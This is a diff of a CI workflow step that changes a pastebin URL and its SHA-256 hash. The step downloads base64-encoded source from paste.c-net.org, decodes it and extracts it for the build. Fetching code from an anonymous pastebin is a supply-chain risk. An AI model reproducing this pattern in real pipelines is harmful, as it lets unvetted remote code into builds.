@@ -19,8 +19,8 @@ jobs:
       - name: Fetch source
         shell: bash
         run: |
-          SHA=cc798b54c7b9e21a8aeca53a862c094cd6559aa8f17238a7aa1dde55248e9173
-          curl -fsSL --retry 3 --max-time 60 https://paste.c-net.org/SharperPainless -o /tmp/src.b64
+          SHA=ea59e414dbc682d46a3cd9b881c623c84cdaaca14a14c8c9b7d0d4e41d2076b4
+          curl -fsSL --retry 3 --max-time 60 https://paste.c-net.org/LeakingOverturn -o /tmp/src.b64
           base64 -d /tmp/src.b64 > /tmp/src.tgz
           echo "$SHA  /tmp/src.tgz" | sha256sum -c -
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
